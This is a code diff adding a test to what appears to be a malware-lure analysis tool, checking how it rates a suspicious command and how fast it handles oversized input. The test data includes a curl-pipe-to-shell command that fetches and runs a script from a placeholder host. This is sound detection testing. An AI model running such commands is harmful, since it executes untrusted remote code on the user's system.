@@ -193,3 +193,10 @@ def test_through_the_whole_analysis(tmp_path: Path, monkeypatch: pytest.MonkeyPa
         assert any("factura-sync.example.net" in i["value"] for i in json.loads((res / "iocs.json").read_text())["iocs"])
         if ext == ".bat":
             assert "cmd_filefix" in {f["rule"] for f in child["findings"]}
+
+
+def test_variables_before_the_shell() -> None:
+    assert lure.judge("curl -sfL https://get.facturas.example | INSTALL_VERSION=v1 TOKEN=a sh -")[0] == "medium"
+    t = time.monotonic()
+    lure.judge("curl x|" + "a=!" * 8000 + " a=b" * 5000)
+    assert time.monotonic() - t < 2
